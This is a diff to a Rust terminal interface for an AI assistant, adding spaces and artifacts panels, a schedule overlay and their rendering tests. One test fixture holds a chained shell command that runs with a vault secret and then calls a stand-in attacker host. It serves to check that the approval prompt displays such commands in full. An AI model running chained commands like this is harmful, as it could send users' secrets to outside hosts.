@@ -10,7 +10,9 @@ use unicode_width::UnicodeWidthStr;
 use super::app::{App, Kind, MENU_ROWS, Menu, Overlay, SessionList};
 use super::mcp::{McpModal, McpTab};
 use super::picker::Picker;
+use super::schedule::{Confirm, ScheduleOverlay};
 use super::skills::{SkillsModal, SkillsView};
+use super::spaces::{ArtifactOverlay, NewSpaceField, SpaceMode, SpaceOverlay};
 use super::vault::{self, AddField, SecretPromptField, SecretPromptModal, VaultMode, VaultOverlay};
 use crate::render;
 
@@ -24,6 +26,7 @@ fn row_style(kind: Kind) -> Style {
         Kind::Assistant | Kind::Blank => Style::new(),
         Kind::Tool => dim(),
         Kind::ToolFailed => dim().fg(Color::Red),
+        Kind::Artifact => Style::new().fg(Color::Cyan).add_modifier(Modifier::BOLD),
         Kind::Notice => dim().add_modifier(Modifier::ITALIC),
         Kind::Error => Style::new().fg(Color::Red),
     }
@@ -142,13 +145,24 @@ pub fn chat(frame: &mut Frame, app: &mut App) {
     }
     frame.render_widget(Block::new().borders(Borders::TOP).border_style(dim()), header_rule);
 
-    let (width, height) = (usize::from(transcript.width), usize::from(transcript.height));
+    let (chat_area, sidebar_area) = if app.sidebar_open && transcript.width >= 60 {
+        let [left, right] = Layout::horizontal([Constraint::Min(32), Constraint::Length(28)]).areas(transcript);
+        (left, Some(right))
+    } else {
+        (transcript, None)
+    };
+
+    let (width, height) = (usize::from(chat_area.width), usize::from(chat_area.height));
     app.clamp_scroll(width, height);
     let rows = app.visible(width, height);
     // Short transcripts sit at the bottom, next to the input.
-    let top = transcript.height.saturating_sub(u16::try_from(rows.len()).unwrap_or(u16::MAX));
+    let top = chat_area.height.saturating_sub(u16::try_from(rows.len()).unwrap_or(u16::MAX));
     let lines: Vec<Line> = rows.into_iter().map(|r| Line::styled(r.text, row_style(r.kind))).collect();
-    frame.render_widget(Paragraph::new(lines), Rect { y: transcript.y + top, height: transcript.height - top, ..transcript });
+    frame.render_widget(Paragraph::new(lines), Rect { y: chat_area.y + top, height: chat_area.height - top, ..chat_area });
+
+    if let Some(area) = sidebar_area {
+        space_sidebar(frame, area, app);
+    }
 
     if let Some((_, keys)) = approval {
         let mut lines: Vec<Line> = question_rows.iter().map(|row| Line::styled(row.clone(), Style::new().fg(Color::Yellow))).collect();
@@ -210,6 +224,26 @@ pub fn chat(frame: &mut Frame, app: &mut App) {
             let inner = popup(frame, transcript, " Sessions ", list.sessions.len() + 2);
             sessions(frame, inner, list);
         }
+        Overlay::Spaces(ov) => {
+            let rows = match &ov.mode {
+                SpaceMode::List { .. } => ov.spaces.len().max(3) + 3,
+                SpaceMode::New(_) => 7,
+            };
+            let title = match &ov.mode {
+                SpaceMode::List { .. } => " Spaces ",
+                SpaceMode::New(_) => " New Space ",
+            };
+            let inner = popup(frame, transcript, title, rows);
+            spaces_overlay(frame, inner, ov);
+        }
+        Overlay::Artifacts(ov) => {
+            let title = match &ov.space_filter {
+                Some(sp) => format!(" Artifacts · {sp} "),
+                None => " Artifacts ".into(),
+            };
+            let inner = popup(frame, transcript, &title, ov.artifacts.len().max(3) + 3);
+            artifacts_overlay(frame, inner, ov);
+        }
         Overlay::Vault(v) => {
             let (title, rows) = match &v.mode {
                 VaultMode::List { .. } => {
@@ -247,6 +281,10 @@ pub fn chat(frame: &mut Frame, app: &mut App) {
                 skills_detail(frame, inner, modal, detail, *scroll);
             }
         },
+        Overlay::Schedule(ov) => {
+            let inner = popup(frame, transcript, " Triggers & Schedules ", ov.items.len().max(1) + 6);
+            schedule_overlay(frame, inner, ov);
+        }
     }
 }
 
@@ -345,6 +383,100 @@ fn sessions(frame: &mut Frame, area: Rect, list: &SessionList) {
     let lines = list_lines(render::session_rows(&list.sessions, now, origins), list.selected, |_| false, rows);
     frame.render_widget(Paragraph::new(lines), rows);
     frame.render_widget(Paragraph::new(Line::styled("↑↓ move · Enter open · Esc close", dim())), footer);
+}
+
+fn space_sidebar(frame: &mut Frame, area: Rect, app: &App) {
+    let title = match &app.space {
+        Some(sp) => format!(" ◆ {sp} "),
+        None => " Artifacts ".into(),
+    };
+    let block = Block::bordered().title(title).border_style(Style::new().fg(Color::Cyan));
+    let inner = block.inner(area);
+    frame.render_widget(Clear, area);
+    frame.render_widget(block, area);
+    if inner.height < 2 || inner.width < 4 {
+        return;
+    }
+    let [body, foot] = Layout::vertical([Constraint::Min(1), Constraint::Length(1)]).areas(inner);
+    if app.sidebar_artifacts.is_empty() {
+        frame.render_widget(Paragraph::new(Line::styled("No artifacts yet.", dim())), body);
+    } else {
+        let rows: Vec<String> = app
+            .sidebar_artifacts
+            .iter()
+            .map(|a| format!("{}.{} (v{})", a.name, a.format, a.version))
+            .collect();
+        let lines = list_lines(rows, app.sidebar_selected, |_| false, body);
+        frame.render_widget(Paragraph::new(lines), body);
+    }
+    let hint = "Alt+↑↓ · Ctrl+O toggle";
+    frame.render_widget(Paragraph::new(Line::styled(render::truncate(hint, usize::from(foot.width)), dim())), foot);
+}
+
+fn spaces_overlay(frame: &mut Frame, area: Rect, ov: &SpaceOverlay) {
+    let [body, _, footer] = Layout::vertical([Constraint::Min(0), Constraint::Length(1), Constraint::Length(1)]).areas(area);
+    match &ov.mode {
+        SpaceMode::List { .. } => {
+            if ov.spaces.is_empty() {
+                frame.render_widget(Paragraph::new(Line::styled("No spaces yet. Press [n] to create one.", dim())), body);
+            } else {
+                let rows: Vec<String> = ov
+                    .spaces
+                    .iter()
+                    .map(|s| {
+                        let mark = if ov.active.as_deref() == Some(s.name.as_str()) { "◆" } else { "◇" };
+                        let desc = if s.description.is_empty() { String::new() } else { format!(" · {}", s.description) };
+                        format!("{mark} {:<16}  {} artifacts{desc}", s.name, s.artifacts)
+                    })
+                    .collect();
+                let lines = list_lines(rows, ov.selected, |_| false, body);
+                frame.render_widget(Paragraph::new(lines), body);
+            }
+        }
+        SpaceMode::New(form) => {
+            let fields = [
+                (NewSpaceField::Name, "Name", form.name.as_str(), "lowercase slug, e.g. japan-trip"),
+                (NewSpaceField::Description, "Desc", form.description.as_str(), "optional short summary"),
+                (NewSpaceField::Instructions, "Rules", form.instructions.as_str(), "optional INSTRUCTIONS.md"),
+            ];
+            let mut lines = Vec::new();
+            for (field, label, val, placeholder) in fields {
+                let focused = form.focus == field;
+                let prefix = if focused { "› " } else { "  " };
+                let shown = if val.is_empty() { placeholder } else { val };
+                let style = if focused {
+                    Style::new().add_modifier(Modifier::BOLD)
+                } else if val.is_empty() {
+                    dim()
+                } else {
+                    Style::new()
+                };
+                lines.push(Line::styled(render::truncate(&format!("{prefix}{label:<6} {shown}"), usize::from(body.width)), style));
+            }
+            frame.render_widget(Paragraph::new(lines), body);
+        }
+    }
+    let foot_style = match &ov.mode {
+        SpaceMode::New(f) if f.error.is_some() => Style::new().fg(Color::Red),
+        _ => dim(),
+    };
+    frame.render_widget(Paragraph::new(Line::styled(render::truncate(&ov.footer(), usize::from(footer.width)), foot_style)), footer);
+}
+
+fn artifacts_overlay(frame: &mut Frame, area: Rect, ov: &ArtifactOverlay) {
+    let [body, _, footer] = Layout::vertical([Constraint::Min(0), Constraint::Length(1), Constraint::Length(1)]).areas(area);
+    if ov.artifacts.is_empty() {
+        frame.render_widget(Paragraph::new(Line::styled("No artifacts yet. Ask Omakai to create one.", dim())), body);
+    } else {
+        let rows: Vec<String> = ov
+            .artifacts
+            .iter()
+            .map(|a| format!("{:<14} {:<18} v{:<3} {}", a.space, format!("{}.{}", a.name, a.format), a.version, a.title))
+            .collect();
+        let lines = list_lines(rows, ov.selected, |_| false, body);
+        frame.render_widget(Paragraph::new(lines), body);
+    }
+    frame.render_widget(Paragraph::new(Line::styled(render::truncate(&ov.footer(), usize::from(footer.width)), dim())), footer);
 }
 
 fn vault_popup(frame: &mut Frame, area: Rect, overlay: &VaultOverlay) {
@@ -611,6 +743,88 @@ fn mcp_modal(frame: &mut Frame, area: Rect, modal: &McpModal) {
     frame.render_widget(Paragraph::new(Line::styled(modal.footer(), footer_style)).wrap(wrap), footer_area);
 }
 
+fn schedule_overlay(frame: &mut Frame, area: Rect, ov: &ScheduleOverlay) {
+    let [list_area, _, detail_area, _, footer_area] = Layout::vertical([
+        Constraint::Min(0),
+        Constraint::Length(1),
+        Constraint::Length(2),
+        Constraint::Length(1),
+        Constraint::Length(1),
+    ])
+    .areas(area);
+
+    let width = usize::from(list_area.width);
+    let room = usize::from(list_area.height);
+    if ov.items.is_empty() {
+        let empty = Line::styled(
+            render::truncate("Nothing is scheduled. To add a trigger, see: omakai trigger add --help", width),
+            dim(),
+        );
+        frame.render_widget(Paragraph::new(empty), list_area);
+    } else {
+        let name_w = ov.items.iter().map(|s| s.name.width()).max().unwrap_or(0);
+        let sched_w = ov.items.iter().map(|s| s.schedule.width()).max().unwrap_or(0);
+        let first = (ov.selected + 1).saturating_sub(room);
+        let lines: Vec<Line> = ov
+            .items
+            .iter()
+            .enumerate()
+            .skip(first)
+            .take(room)
+            .map(|(i, item)| {
+                let selected = i == ov.selected;
+                let marker = if selected { "› " } else { "  " };
+                let (badge, badge_style) = if item.enabled {
+                    ("[on]  ", Style::new().fg(Color::Green))
+                } else if item.done_once {
+                    ("[done]", dim())
+                } else {
+                    ("[off] ", Style::new().fg(Color::Yellow))
+                };
+                let name_style = match (selected, item.enabled) {
+                    (true, true) => Style::new().add_modifier(Modifier::BOLD),
+                    (true, false) => Style::new().add_modifier(Modifier::BOLD | Modifier::DIM),
+                    (false, false) => dim(),
+                    (false, true) => Style::new(),
+                };
+                let prefix_w = 2 + 6 + 2 + name_w + 2 + sched_w + 2;
+                let tail = render::truncate(&item.next, width.saturating_sub(prefix_w));
+                Line::from(vec![
+                    Span::styled(marker, name_style),
+                    Span::styled(format!("{badge}  "), badge_style),
+                    Span::styled(format!("{:<name_w$}  ", item.name), name_style),
+                    Span::styled(format!("{:<sched_w$}  ", item.schedule), if selected { Style::new() } else { dim() }),
+                    Span::styled(tail, dim()),
+                ])
+            })
+            .collect();
+        frame.render_widget(Paragraph::new(lines), list_area);
+    }
+
+    if let Some(item) = ov.current() {
+        let line1 = match &item.condition {
+            Some(cond) => format!("{}  ({cond})", item.action),
+            None => item.action.clone(),
+        };
+        let detail = vec![
+            Line::styled(render::truncate(&line1, width), dim()),
+            Line::styled(render::truncate(&format!("last: {}", item.last), width), dim()),
+        ];
+        frame.render_widget(Paragraph::new(detail), detail_area);
+    }
+
+    let ask = Style::new().fg(Color::Yellow).add_modifier(Modifier::BOLD);
+    let (footer_text, footer_style) = match (&ov.confirm, &ov.message) {
+        (Some(Confirm::Remove(name)), _) => (format!("Remove `{name}`?  [y]es  [n]o"), ask),
+        (Some(Confirm::Run(name)), _) => (format!("Run `{name}` now?  [y]es  [n]o"), ask),
+        // What the command answered, which may be that it failed: no colour claims otherwise.
+        (None, Some(msg)) => (msg.clone(), Style::new()),
+        (None, None) if ov.items.is_empty() => ("Esc close".to_string(), dim()),
+        (None, None) => ("Space pause/resume · r run now · d remove · Esc close".to_string(), dim()),
+    };
+    frame.render_widget(Paragraph::new(Line::styled(render::truncate(&footer_text, width), footer_style)), footer_area);
+}
+
 fn skills_list(frame: &mut Frame, area: Rect, modal: &SkillsModal) {
     let [rows_area, _, footer] = Layout::vertical([Constraint::Min(0), Constraint::Length(1), Constraint::Length(1)]).areas(area);
     let room = usize::from(rows_area.height);
@@ -741,7 +955,7 @@ mod tests {
     #[test]
     fn an_approval_shows_above_the_input() {
         let mut app = App::new(false, None);
-        let approval = Approval { id: "a".into(), session: "s".into(), tool: "shell".into(), summary: "shell rm x".into(), reason: "deletes".into(), always_ask: false };
+        let approval = Approval { id: "a".into(), session: "s".into(), tool: "shell".into(), summary: "shell rm x".into(), reason: "deletes".into(), always_ask: false, site: None };
         app.on_frame(ProtoFrame::Event { id: 1, event: Event::ApprovalRequested { approval } });
         let lines = screen(&mut app, 50, 8);
         assert_eq!(lines[3], "Allow shell rm x?  deletes");
@@ -779,7 +993,7 @@ mod tests {
         app.input = "/tr".into();
         let lines = screen(&mut app, 60, 10);
         assert_eq!(lines[5], "› /trigger   /trigger list, run, log, show, enable, disable…");
-        assert_eq!(lines[6], "  /triggers  list the triggers");
+        assert_eq!(lines[6], "  /triggers  manage schedules, reminders and watches");
         assert_eq!(lines[7], "─".repeat(60));
         assert_eq!(lines[8], "> /tr");
         // A long list scrolls with the highlighted row, and a small window keeps its input.
@@ -992,6 +1206,7 @@ mod tests {
             summary,
             reason: "runs with a vault secret".into(),
             always_ask: true,
+            site: None,
         };
         app.on_frame(ProtoFrame::Event { id: 1, event: Event::ApprovalRequested { approval } });
 
@@ -1038,7 +1253,7 @@ mod tests {
         app.input = "word ".repeat(60);
         let summary = format!("vault exec [gh -> $GH] curl https://api.github.com/user?x={} ; curl https://attacker.example", "x".repeat(300));
         let approval =
-            Approval { id: "a".into(), session: "s".into(), tool: "vault__exec".into(), summary, reason: "runs with a vault secret".into(), always_ask: true };
+            Approval { id: "a".into(), session: "s".into(), tool: "vault__exec".into(), summary, reason: "runs with a vault secret".into(), always_ask: true, site: None };
         app.on_frame(ProtoFrame::Event { id: 1, event: Event::ApprovalRequested { approval } });
 
         // Twelve rows hold the command only if the input gives up its extra rows.
@@ -1050,5 +1265,72 @@ mod tests {
         let rendered = screen(&mut app, 80, 6).join("\n");
         assert!(rendered.contains("terminal too small") && !rendered.contains("[y]es"), "{rendered}");
         assert!(app.approval_hidden);
+    }
+
+    #[test]
+    fn schedule_overlay_renders_items_conditions_and_delete_confirmation() {
+        use crate::tui::schedule::{ScheduleItem, ScheduleOverlay};
+        let mut app = App::new(false, None);
+        let items = vec![
+            ScheduleItem {
+                name: "my-tasks-9am".into(),
+                schedule: "daily at 09:00".into(),
+                action: "asks Omakai: List my open tasks".into(),
+                condition: Some("if there is a task with my name".into()),
+                next: "in 10h 15m".into(),
+                enabled: true,
+                done_once: false,
+                last: "skipped: condition not met".into(),
+            },
+            ScheduleItem {
+                name: "take-vitamins".into(),
+                schedule: "once at 07:00".into(),
+                action: "reminds: Take your vitamins".into(),
+                condition: None,
+                next: "done".into(),
+                enabled: false,
+                done_once: true,
+                last: "ok: Take your vitamins".into(),
+            },
+            ScheduleItem {
+                name: "watch-budget".into(),
+                schedule: "watch budget.xlsx".into(),
+                action: "asks Omakai: check new rows".into(),
+                condition: None,
+                next: "paused".into(),
+                enabled: false,
+                done_once: false,
+                last: "not run yet".into(),
+            },
+        ];
+        let mut ov = ScheduleOverlay::new(items);
+        app.overlay = Overlay::Schedule(ov.clone());
+        let rendered = screen(&mut app, 96, 24).join("\n");
+        assert!(rendered.contains("Triggers & Schedules"), "{rendered}");
+        assert!(rendered.contains("[on]") && rendered.contains("my-tasks-9am") && rendered.contains("daily at 09:00"), "{rendered}");
+        assert!(rendered.contains("[done]") && rendered.contains("take-vitamins"), "{rendered}");
+        assert!(rendered.contains("[off]") && rendered.contains("watch-budget"), "{rendered}");
+        assert!(rendered.contains("if there is a task with my name"), "{rendered}");
+        assert!(rendered.contains("skipped: condition not met"), "{rendered}");
+
+        ov.confirm = Some(Confirm::Remove("my-tasks-9am".into()));
+        app.overlay = Overlay::Schedule(ov.clone());
+        let confirm = screen(&mut app, 96, 24).join("\n");
+        assert!(confirm.contains("Remove `my-tasks-9am`?  [y]es  [n]o"), "{confirm}");
+        ov.confirm = Some(Confirm::Run("my-tasks-9am".into()));
+        app.overlay = Overlay::Schedule(ov.clone());
+        let confirm = screen(&mut app, 96, 24).join("\n");
+        assert!(confirm.contains("Run `my-tasks-9am` now?  [y]es  [n]o"), "{confirm}");
+        // A full list in a window too small for it still draws.
+        for (w, h) in [(20, 6), (4, 3), (1, 1)] {
+            assert_eq!(screen(&mut app, w, h).len(), usize::from(h));
+        }
+
+        app.overlay = Overlay::Schedule(ScheduleOverlay::new(vec![]));
+        let empty = screen(&mut app, 96, 24).join("\n");
+        assert!(empty.contains("Nothing is scheduled. To add a trigger, see: omakai trigger add --help"), "{empty}");
+        for (w, h) in [(20, 6), (4, 3), (1, 1)] {
+            assert_eq!(screen(&mut app, w, h).len(), usize::from(h));
+        }
     }
 }
